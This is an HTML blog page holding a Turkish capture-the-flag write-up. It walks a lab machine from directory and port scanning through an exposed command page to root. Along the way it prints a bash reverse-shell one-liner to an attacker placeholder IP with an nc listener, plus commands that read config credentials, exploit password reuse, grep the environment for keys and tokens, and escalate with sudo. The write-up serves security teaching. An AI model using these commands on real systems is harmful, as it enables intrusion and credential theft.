@@ -1,0 +1,153 @@
+<!doctype html>
+<html lang="tr">
+
+<head>
+  <meta charset="UTF-8" />
+  <link rel="icon" type="image/x-icon" href="/favicon.ico" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>CTF Çözümü: Information Disclosure ve Privilege Escalation | Gallipoli</title>
+  <meta name="description" content="Senaryo üzerinde bilgi ifşası, açıkta bırakılan geliştirme dizinleri, parola tekrar kullanımı ve hatalı sudo yetkilendirmesi üzerinden ilerlenen bu write-up&#39;ta; keşif, ilk erişim, lateral movement ve privilege escalation adımları incelenmektedir.">
+  <meta name="robots" content="max-image-preview:large">
+  <meta name="author" content="Osman Erdem Dutar">
+  <meta property="og:site_name" content="Gallipoli">
+  <meta property="og:locale" content="tr_TR">
+  <meta property="og:title" content="CTF Çözümü: Information Disclosure ve Privilege Escalation | Gallipoli">
+  <meta property="og:description" content="Senaryo üzerinde bilgi ifşası, açıkta bırakılan geliştirme dizinleri, parola tekrar kullanımı ve hatalı sudo yetkilendirmesi üzerinden ilerlenen bu write-up&#39;ta; keşif, ilk erişim, lateral movement ve privilege escalation adımları incelenmektedir.">
+  <meta property="og:image" content="https://gallipoli.xyz/blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/scenerio.png">
+  <meta property="og:image:alt" content="CTF Çözümü: Information Disclosure ve Privilege Escalation">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://gallipoli.xyz/blog/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/">
+  <meta property="article:published_time" content="2026-05-17T13:57:05Z">
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:site" content="@Gallipolixyz">
+  <meta name="twitter:title" content="CTF Çözümü: Information Disclosure ve Privilege Escalation | Gallipoli">
+  <meta name="twitter:description" content="Senaryo üzerinde bilgi ifşası, açıkta bırakılan geliştirme dizinleri, parola tekrar kullanımı ve hatalı sudo yetkilendirmesi üzerinden ilerlenen bu write-up&#39;ta; keşif, ilk erişim, lateral movement ve privilege escalation adımları incelenmektedir.">
+  <meta name="twitter:image" content="https://gallipoli.xyz/blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/scenerio.png">
+  <meta name="twitter:image:alt" content="CTF Çözümü: Information Disclosure ve Privilege Escalation">
+  <link rel="alternate" type="application/rss+xml" title="Gallipoli Cybersecurity Blog" href="/feed.xml">
+  <link rel="canonical" href="https://gallipoli.xyz/blog/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/">
+  <script id="page-structured-data" type="application/ld+json">{"@context":"https://schema.org","@graph":[{"@type":"Organization","@id":"https://gallipoli.xyz/#organization","name":"Gallipoli","alternateName":["Gallipolixyz","gallipoli.xyz"],"description":[{"@value":"Gallipoli (gallipoli.xyz) is a volunteer cybersecurity community that publishes Turkish and English articles, hosts online events, and offers learning tracks and career support.","@language":"en"},{"@value":"Gallipoli (gallipoli.xyz), Türkçe ve İngilizce yazılar yayımlayan, çevrim içi etkinlikler düzenleyen, eğitim alanları ve kariyer desteği sunan gönüllü bir siber güvenlik topluluğudur.","@language":"tr"}],"slogan":"A hacker saved my life","email":"contact@gallipoli.xyz","url":"https://gallipoli.xyz/","logo":"https://gallipoli.xyz/assets/GallipoliLogo.png","sameAs":["https://www.linkedin.com/company/gallipolixyz/","https://www.youtube.com/@gallipolixyz","https://www.instagram.com/gallipolixyz/","https://x.com/Gallipolixyz","https://t.me/gallipolixyz","https://github.com/gallipolixyz","https://kick.com/gallipolixyz"]},{"@type":"WebSite","@id":"https://gallipoli.xyz/#website","name":"Gallipoli","alternateName":["Gallipolixyz","gallipoli.xyz"],"url":"https://gallipoli.xyz/","publisher":{"@id":"https://gallipoli.xyz/#organization"},"inLanguage":["en","tr"]},{"@type":"WebPage","@id":"https://gallipoli.xyz/blog/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/#webpage","name":"CTF Çözümü: Information Disclosure ve Privilege Escalation","description":"Senaryo üzerinde bilgi ifşası, açıkta bırakılan geliştirme dizinleri, parola tekrar kullanımı ve hatalı sudo yetkilendirmesi üzerinden ilerlenen bu write-up'ta; keşif, ilk erişim, lateral movement ve privilege escalation adımları incelenmektedir.","url":"https://gallipoli.xyz/blog/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/","inLanguage":"tr","isPartOf":{"@id":"https://gallipoli.xyz/#website"},"mainEntity":{"@id":"https://gallipoli.xyz/blog/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/#article"},"breadcrumb":{"@id":"https://gallipoli.xyz/blog/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/#breadcrumb"}},{"@type":"BreadcrumbList","@id":"https://gallipoli.xyz/blog/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/#breadcrumb","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://gallipoli.xyz/"},{"@type":"ListItem","position":2,"name":"Blog","item":"https://gallipoli.xyz/blog/"},{"@type":"ListItem","position":3,"name":"CTF Çözümü: Information Disclosure ve Privilege Escalation","item":"https://gallipoli.xyz/blog/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/"}]},{"@type":"BlogPosting","@id":"https://gallipoli.xyz/blog/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/#article","url":"https://gallipoli.xyz/blog/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/","headline":"CTF Çözümü: Information Disclosure ve Privilege Escalation","description":"Senaryo üzerinde bilgi ifşası, açıkta bırakılan geliştirme dizinleri, parola tekrar kullanımı ve hatalı sudo yetkilendirmesi üzerinden ilerlenen bu write-up'ta; keşif, ilk erişim, lateral movement ve privilege escalation adımları incelenmektedir.","inLanguage":"tr","image":"https://gallipoli.xyz/blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/scenerio.png","keywords":["ctf","writeup","linux"],"datePublished":"2026-05-17T13:57:05Z","author":{"@type":"Person","name":"Osman Erdem Dutar"},"publisher":{"@id":"https://gallipoli.xyz/#organization"},"mainEntityOfPage":{"@id":"https://gallipoli.xyz/blog/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/#webpage"}}]}</script>
+  <!-- Google tag (gtag.js) -->
+  <script async src="https://www.googletagmanager.com/gtag/js?id=G-QWGSJB3DHZ"></script>
+  <script>
+    window.dataLayer = window.dataLayer || [];
+    function gtag() { dataLayer.push(arguments); }
+    gtag('js', new Date());
+
+    gtag('config', 'G-QWGSJB3DHZ', { send_page_view: false });
+  </script>
+  <script type="module" crossorigin src="/assets/index-DRYgEn3J.js"></script>
+  <link rel="modulepreload" crossorigin href="/assets/animations-BvHTwIYM.js">
+  <link rel="modulepreload" crossorigin href="/assets/vendor-CJi6exXm.js">
+  <link rel="modulepreload" crossorigin href="/assets/icons-DwQ1p4Bw.js">
+  <link rel="stylesheet" crossorigin href="/assets/index-CpLkmWVE.css">
+</head>
+
+<body>
+  <div id="root"><div class="min-h-screen bg-black text-white"><nav aria-label="Main navigation" lang="en" class="mx-auto flex max-w-5xl flex-wrap gap-4 px-5 pt-5"><a class="underline" href="/">Home</a><a class="underline" href="/about/">About</a><a class="underline" href="/programs/">Programs</a><a class="underline" href="/events/">Events</a><a class="underline" href="/blog/">Blog</a><a class="underline" href="/teams/">Team</a><a class="underline" href="/contact/">Contact</a></nav><main id="main-content" class="mx-auto w-full max-w-5xl px-5 py-10"><nav aria-label="Breadcrumb" class="mb-5"><ol><li><a class="underline" href="/">Home</a></li><li><a class="underline" href="/blog/">Blog</a></li><li aria-current="page">CTF Çözümü: Information Disclosure ve Privilege Escalation</li></ol></nav><article class="prose prose-invert max-w-none break-words"><header><h1 id="ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine">CTF Çözümü: Information Disclosure ve Privilege Escalation</h1><p>Osman Erdem Dutar · <time datetime="2026-05-17T13:57:05Z">17 Mayıs 2026</time></p></header><h2 id="giriş-ve-makine-özeti">Giriş ve Makine Özeti</h2>
+<p>Bu makinemiz, karmaşık exploit zincirleri yerine bilgi ifşası ve hatalı yapılandırmalara odaklanan bir CTF senaryosudur. Makinenin çözüm sürecinde spesifik bir zafiyet sömürüsüne (exploitation) ihtiyaç duyulmamış; bunun yerine titiz bir numaralandırma (enumeration) süreci yürütülmüştür. Makine, geliştirme ortamlarının canlı sisteme taşınmasının, parola tekrar kullanımının ve denetimsiz sudo yetkilerinin yaratacağı riskleri pratik bir şekilde göstermektedir.</p>
+<p><img src="/blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/scenerio.png" alt="scenerio" loading="lazy" decoding="async"/></p>
+<h2 id="ctfin-çözümü-">CTF’in çözümü :</h2>
+<h2 id="reconnaissance">Reconnaissance:</h2>
+<h3 id="1-sorunun-çözümü">1. Sorunun Çözümü</h3>
+<p>Siteyi inceliyoruz ama herhangi bir proje sayfası göremiyoruz burdan sonra sitede daha fazla vakit kaybetmeden belki alt dizinlerindedir diyerek ffuf taraması yapıyoruz.</p>
+<pre><code class="language-bash">ffuf -w /usr/share/wordlists/dirb/common.txt -u http://williamtaylor.hv/FUZZ -e .txt,.php,.html -mc 200,301,302 -s
+</code></pre>
+<ul>
+<li><code>-w</code>: wordlist path</li>
+<li><code>-u</code>: target URL with <code>FUZZ</code> placeholder</li>
+<li><code>-e</code>: extensions to test</li>
+<li><code>-mc</code>: HTTP status codes to match</li>
+<li><code>-s</code>: silent mode</li>
+</ul>
+<p>tarama sonucunda şu dizinler karşımıza çıkıyor.
+<img src="/blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/output-of-nmapScanning.png" alt="output-of-nmapScanning" loading="lazy" decoding="async"/>
+buradaki projects dizinine gittiğimiz de 1. sorunun cevabını bulmuş oluyoruz.</p>
+<h2 id="2-sorunun-çözümü">2. Sorunun Çözümü</h2>
+<p>bu noktadan sonra sisteme giriş yapmalıyız veri toplayarak daha fazla ilerleyemiyoruz. Bu aşamada ffuf taraması ile nmap taraması yapıp sonuçlarına göz atalım.</p>
+<pre><code class="language-bash">nmap -sV -sC -p- -T4 &lt;Target_Url&gt;
+</code></pre>
+<ul>
+<li><code>-sV</code>: scan the version</li>
+<li><code>-sC</code>: use basic scripts</li>
+<li><code>-p-</code>: scan all ports</li>
+<li><code>-T4</code>: Aggressive mod</li>
+</ul>
+<p>The relevant open services are:</p>
+<pre><code class="language-text">22/tcp   open  ssh
+80/tcp   open  http
+3306/tcp open  mysql
+5432/tcp open  postgresql
+</code></pre>
+<p>nmapten 4 farklı çıktı aldık. Açık portlarda kullanılan versiyonlarda exploit var mı diye bakalım. Bu işlem de ben <code>Searchsploiti</code> tercih ettim isteyen metasploit de kullanabilir.</p>
+<p><img src="/blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/search-exploits-from-version.png" alt="search-exploits-from-version" loading="lazy" decoding="async"/></p>
+<p>bu kısımı bir kenara not aldık şimdilik dursun. Burası sıradan reconnaissance kısmıydı.</p>
+<p>Hatırlarsanız ffuf taramamızın sonucunda “<code>devtools</code>“ diye bir dizin çıkmıştı. Bu devolopersin açıkta bırakmaması gerektiği ama yanlışlıkla açıkta bıraktığı bir dizin. Hemen odağımızı buraya çevirelim. Eğer bir şey bulamazsak nmap çıktımızı yorumlarız.</p>
+<h2 id="initial-access">Initial Access</h2>
+<p>“devtoolsa” girdiğimiz de “command-line.php” ile karşılaşıyoruz.</p>
+<p>whoami yazdığımızda www-data olduğumuzu gördük.</p>
+<p>buraya komut yazmak hem zahmetli hem de arka arkaya komut yazmak konforsuz olduğu için reverse shell alalım.</p>
+<pre><code class="language-bash">nc -lvnp 4444
+</code></pre>
+<p>Kali de 4444 portunu dinlemeye aldık.</p>
+<pre><code class="language-bash">bash -c &#x27;bash -i &gt;&amp; /dev/tcp/YOUR_TUN0_IP/4444 0&gt;&amp;1&#x27;
+</code></pre>
+<p>webde de ilgili kodu girdik bu noktadan sonra kendi CMD’imizdeyiz.</p>
+<p>Buradan sonra işlemlere başlamadan önce yetki yükseltebilirmiyiz diye kontrol edelim.</p>
+<p>Yetkilerimize bakmak için “<code>sudo -l</code>” yaptığımız da hata ile karşılaşıyoruz. Bize bir bilgi vermedi maalesef.</p>
+<p>Shell elde edildikten sonra sistemdeki standart SUID dosyaları kontrol ettik.</p>
+<pre><code class="language-bash">find / -perm -u=s -type f 2&gt;/dev/null
+</code></pre>
+<p><img src="/blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/Executable-files-with-SUID-permissions.png" alt="Executable-files-with-SUID-permissions" loading="lazy" decoding="async"/></p>
+<p>ancak istismar edilebilir bir dosyaya rastlamadık. Hepsi default dosyalar.</p>
+<h2 id="configuration-disclosure">Configuration Disclosure</h2>
+<p>Aklımıza ffuf taramasından çıkan “config.php” geliyor sitede bakamamıştık buradan bakmayı deneyelim.</p>
+<pre><code class="language-bash">cd /var/www/williamtaylor.hv
+ls -la
+cat config.php
+</code></pre>
+<p><img src="/blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/inside-the-configPhp.png" alt="inside-the-config.php" loading="lazy" decoding="async"/></p>
+<p>Configuration filelar kimlik bilgilerini açığa çıkarır. Bu durum <code>lateral movement</code> için başlangıç noktası haline gelir.</p>
+<h2 id="lateral-movement">Lateral Movement</h2>
+<p>bu noktada william kullanıcısına ulaşmayı denedik ve şifre istedi. Bu noktada database şifresi ve kullanıcı şifresi aynıdır diye tahmin yürütüp karşımıza çıkan şifreyi deniyoruz. Burada parola tekrar kullanımı (password reuse) zafiyetini görüyoruz. Bu William’ın sistemine sızmamıza sebep oluyor.</p>
+<p>William olarak giriş yapabildik artık sistemde gerçek bir kullanıcıyız.</p>
+<p>Bu noktadan sonra 2. soruda bizden istenen şeye geliyoruz, kullanıcının bilgilerini databasede araştırıyoruz.</p>
+<p>bu noktadan sonra elimizde olan şifre ile sql e bağlandıktan sonra birkaç basit sql komutu ile ilgili tabloya ulaşıp içinden en çok harcama yapan kullanıcıya ulaşıyoruz.</p>
+<p><img src="/blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/result-of-the-sql-commands.png" alt="result-of-the-sql-commands" loading="lazy" decoding="async"/></p>
+<h2 id="git-metadata-discovery">Git Metadata Discovery</h2>
+<p>Burada 3. sorunun çözümünü arıyoruz.</p>
+<pre><code class="language-bash">cat ~/.gitconfig
+git config --global user.email
+</code></pre>
+<p>Bu noktada 2 farklı şekilde github e-postasına ulaşmak için yolumuz var ve burda 2 side bizi doğru cevaba götürüyor.</p>
+<h3 id="1--global-git-yapılandırma-dosyasını-okumak">1- Global Git Yapılandırma Dosyasını Okumak</h3>
+<p>Geliştiriciler genellikle tüm projelerinde geçerli olması için Git ayarlarını global olarak yaparlar. Bu ayarlar kullanıcının ev dizinindeki (Home Directory) gizli bir dosyada tutulur: <code>.gitconfig</code></p>
+<h3 id="2--git-komutunun-kendisini-kullanmak">2- Git Komutunun Kendisini Kullanmak</h3>
+<p>Eğer dosyayı okumak yerine doğrudan Git aracına &quot;Senin global e-posta adresin ne?&quot; diye sormak istersen, şu komutu kullanabilirsin:</p>
+<p><img src="/blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/gitconfig-results.png" alt="gitconfig-results" loading="lazy" decoding="async"/></p>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<ol start="4">
+<li>sorunun çözümünü arıyoruz</li>
+</ol>
+<p>Bu noktada klasörlerin içerisinde baya dolaştım. History dosyalarını okudum, sistemdeki bütün git depolarını buldum ve inceledim, environment variables de arama yaptım ama işimize yarayan bir şey çıkmadı.</p>
+<pre><code class="language-bash">find / -type d -name &quot;.git&quot; 2&gt;/dev/null
+env | grep -iE &quot;key|token|git|api&quot;
+</code></pre>
+<p>Baya vakit harcadıktan sonra root dizinine erişemediğimi gördüm ve bir şeylerin gizlendiğini düşündüm ki düşünmekte de haklıymışım. Bu noktada tekrar yetki yükseltmeye çalıştım.</p>
+<p>ilk olarak williamın yetkilerine bakalım</p>
+<pre><code class="language-bash">sudo -l
+</code></pre>
+<p><img src="/blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/resultsOf-sudo-l.png" alt="resultsOf-sudo-l" loading="lazy" decoding="async"/></p>
+<p>(ALL : ALL) ALL gördük !!! bunun anlamı william aslında gizli bir rootmuş</p>
+<pre><code class="language-bash">sudo su
+</code></pre>
+<p>root olduk!!!</p>
+<p><img src="/blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/inside-of-root.png" alt="inside-of-root" loading="lazy" decoding="async"/></p>
+<p>başından beri şüphelendiğimiz root klasörünün altında yer alan .env i okuduğumuzda github apı keyimizi de almış oluyoruz böylelikle maceramız bitiyor.</p>
+<h2 id="conclusion">Conclusion</h2>
+<p>Bu senaryo; açık unutulan test dizinlerinin, parola tekrar kullanımının ve gereksiz verilen sudo ALL yetkisinin bir sistemi nasıl tamamen ele verdiğini gösteren pratik bir örnektir.</p>
+<hr/>
+<p><a href="https://www.linkedin.com/in/osmanerdemdutar/">My Linkedin</a></p></article><section class="mt-8" id="related-articles"><h2 class="text-2xl font-bold">İlgili yazılar</h2><ul><li><a class="underline" href="/blog/htb-reactor-writeup/">Reactor: Sıfır Tıklamalı Bir RCE&#39;den Root Shell&#39;e</a></li><li><a class="underline" href="/blog/easypeasy-writeup/">TryHackMe - EasyPeasy CTF Write-up</a></li><li><a class="underline" href="/blog/ctf-solution-wordpress-royal-elementor-to-root-gridloy/">CTF Çözümü: WordPress Royal Elementor Exploit ile Root’a Erişim</a></li></ul></section><p class="mt-6"><a class="underline" href="/blog/">Tüm yazılar</a></p></main></div></div><script id="initial-article" type="application/json">{"slug":"ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine","content":"\n\n## Giriş ve Makine Özeti\n\nBu makinemiz, karmaşık exploit zincirleri yerine bilgi ifşası ve hatalı yapılandırmalara odaklanan bir CTF senaryosudur. Makinenin çözüm sürecinde spesifik bir zafiyet sömürüsüne (exploitation) ihtiyaç duyulmamış; bunun yerine titiz bir numaralandırma (enumeration) süreci yürütülmüştür. Makine, geliştirme ortamlarının canlı sisteme taşınmasının, parola tekrar kullanımının ve denetimsiz sudo yetkilerinin yaratacağı riskleri pratik bir şekilde göstermektedir.\n\n![scenerio]\n\n\n## CTF’in çözümü :\n\n## Reconnaissance:\n\n### 1. Sorunun Çözümü\nSiteyi inceliyoruz ama herhangi bir proje sayfası göremiyoruz burdan sonra sitede daha fazla vakit kaybetmeden belki alt dizinlerindedir diyerek ffuf taraması yapıyoruz.\n\n```bash\nffuf -w /usr/share/wordlists/dirb/common.txt -u http://williamtaylor.hv/FUZZ -e .txt,.php,.html -mc 200,301,302 -s\n```\n\n- `-w`: wordlist path\n- `-u`: target URL with `FUZZ` placeholder\n- `-e`: extensions to test\n- `-mc`: HTTP status codes to match\n- `-s`: silent mode\n\ntarama sonucunda şu dizinler karşımıza çıkıyor.\n![output-of-nmapScanning]\nburadaki projects dizinine gittiğimiz de 1. sorunun cevabını bulmuş oluyoruz.\n\n\n## 2. Sorunun Çözümü\n\nbu noktadan sonra sisteme giriş yapmalıyız veri toplayarak daha fazla ilerleyemiyoruz. Bu aşamada ffuf taraması ile nmap taraması yapıp sonuçlarına göz atalım.\n\n```bash\nnmap -sV -sC -p- -T4 \u003cTarget_Url>\n```\n\n- `-sV`: scan the version\n- `-sC`: use basic scripts\n- `-p-`: scan all ports\n- `-T4`: Aggressive mod\n\nThe relevant open services are:\n\n```text\n22/tcp   open  ssh\n80/tcp   open  http\n3306/tcp open  mysql\n5432/tcp open  postgresql\n```\n\nnmapten 4 farklı çıktı aldık. Açık portlarda kullanılan versiyonlarda exploit var mı diye bakalım. Bu işlem de ben `Searchsploiti` tercih ettim isteyen metasploit de kullanabilir.\n\n![search-exploits-from-version]\n\nbu kısımı bir kenara not aldık şimdilik dursun. Burası sıradan reconnaissance kısmıydı.\n\nHatırlarsanız ffuf taramamızın sonucunda “`devtools`“ diye bir dizin çıkmıştı. Bu devolopersin açıkta bırakmaması gerektiği ama yanlışlıkla açıkta bıraktığı bir dizin. Hemen odağımızı buraya çevirelim. Eğer bir şey bulamazsak nmap çıktımızı yorumlarız.\n\n\n\n## Initial Access\n\n“devtoolsa” girdiğimiz de “command-line.php” ile karşılaşıyoruz.\n\nwhoami yazdığımızda www-data olduğumuzu gördük.\n\nburaya komut yazmak hem zahmetli hem de arka arkaya komut yazmak konforsuz olduğu için reverse shell alalım.\n\n\n```bash\nnc -lvnp 4444\n```\nKali de 4444 portunu dinlemeye aldık.\n\n```bash\nbash -c 'bash -i >& /dev/tcp/YOUR_TUN0_IP/4444 0>&1'\n```\n\nwebde de ilgili kodu girdik bu noktadan sonra kendi CMD’imizdeyiz.\n\n\nBuradan sonra işlemlere başlamadan önce yetki yükseltebilirmiyiz diye kontrol edelim.\n\nYetkilerimize bakmak için “`sudo -l`” yaptığımız da hata ile karşılaşıyoruz. Bize bir bilgi vermedi maalesef.\n\nShell elde edildikten sonra sistemdeki standart SUID dosyaları kontrol ettik.\n\n```bash\nfind / -perm -u=s -type f 2>/dev/null\n```\n\n![Executable-files-with-SUID-permissions]\n\nancak istismar edilebilir bir dosyaya rastlamadık. Hepsi default dosyalar.\n\n\n## Configuration Disclosure\n\nAklımıza ffuf taramasından çıkan “config.php” geliyor sitede bakamamıştık buradan bakmayı deneyelim.\n\n```bash\ncd /var/www/williamtaylor.hv\nls -la\ncat config.php\n```\n![inside-the-config.php]\n\nConfiguration filelar kimlik bilgilerini açığa çıkarır. Bu durum `lateral movement` için başlangıç noktası haline gelir.\n\n## Lateral Movement\n\nbu noktada william kullanıcısına ulaşmayı denedik ve şifre istedi. Bu noktada database şifresi ve kullanıcı şifresi aynıdır diye tahmin yürütüp karşımıza çıkan şifreyi deniyoruz. Burada parola tekrar kullanımı (password reuse) zafiyetini görüyoruz. Bu William’ın sistemine sızmamıza sebep oluyor.\n\nWilliam olarak giriş yapabildik artık sistemde gerçek bir kullanıcıyız.\n\nBu noktadan sonra 2. soruda bizden istenen şeye geliyoruz, kullanıcının bilgilerini databasede araştırıyoruz.\n\nbu noktadan sonra elimizde olan şifre ile sql e bağlandıktan sonra birkaç basit sql komutu ile ilgili tabloya ulaşıp içinden en çok harcama yapan kullanıcıya ulaşıyoruz.\n\n![result-of-the-sql-commands]\n\n## Git Metadata Discovery\n\nBurada 3. sorunun çözümünü arıyoruz.\n\n```bash\ncat ~/.gitconfig\ngit config --global user.email\n```\n\nBu noktada 2 farklı şekilde github e-postasına ulaşmak için yolumuz var ve burda 2 side bizi doğru cevaba götürüyor.\n\n### 1- Global Git Yapılandırma Dosyasını Okumak\nGeliştiriciler genellikle tüm projelerinde geçerli olması için Git ayarlarını global olarak yaparlar. Bu ayarlar kullanıcının ev dizinindeki (Home Directory) gizli bir dosyada tutulur: `.gitconfig`\n\n### 2- Git Komutunun Kendisini Kullanmak\nEğer dosyayı okumak yerine doğrudan Git aracına \"Senin global e-posta adresin ne?\" diye sormak istersen, şu komutu kullanabilirsin:\n\n![gitconfig-results]\n\n## Privilege Escalation\n4. sorunun çözümünü arıyoruz\n\nBu noktada klasörlerin içerisinde baya dolaştım. History dosyalarını okudum, sistemdeki bütün git depolarını buldum ve inceledim, environment variables de arama yaptım ama işimize yarayan bir şey çıkmadı.\n\n\n```bash\nfind / -type d -name \".git\" 2>/dev/null\nenv | grep -iE \"key|token|git|api\"\n```\n\nBaya vakit harcadıktan sonra root dizinine erişemediğimi gördüm ve bir şeylerin gizlendiğini düşündüm ki düşünmekte de haklıymışım. Bu noktada tekrar yetki yükseltmeye çalıştım.\n\nilk olarak williamın yetkilerine bakalım\n```bash\nsudo -l\n```\n![resultsOf-sudo-l]\n\n(ALL : ALL) ALL gördük !!! bunun anlamı william aslında gizli bir rootmuş\n\n```bash\nsudo su\n```\nroot olduk!!!\n\n![inside-of-root]\n\nbaşından beri şüphelendiğimiz root klasörünün altında yer alan .env i okuduğumuzda github apı keyimizi de almış oluyoruz böylelikle maceramız bitiyor.\n\n\n## Conclusion\n\nBu senaryo; açık unutulan test dizinlerinin, parola tekrar kullanımının ve gereksiz verilen sudo ALL yetkisinin bir sistemi nasıl tamamen ele verdiğini gösteren pratik bir örnektir.\n\n---\n[My Linkedin](https://www.linkedin.com/in/osmanerdemdutar/)\n\n[scenerio]: /blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/scenerio.png\n[output-of-nmapScanning]: /blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/output-of-nmapScanning.png\n[search-exploits-from-version]: /blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/search-exploits-from-version.png\n[Executable-files-with-SUID-permissions]: /blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/Executable-files-with-SUID-permissions.png\n[inside-the-config.php]: /blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/inside-the-configPhp.png\n[result-of-the-sql-commands]: /blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/result-of-the-sql-commands.png\n[gitconfig-results]: /blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/gitconfig-results.png\n[resultsOf-sudo-l]: /blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/resultsOf-sudo-l.png\n[inside-of-root]: /blogs/img/ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine/inside-of-root.png\n","headingId":"ctf-solution-information-disclosure-and-privilege-escalation-on-the-machine"}</script>
+</body>
+
+</html>
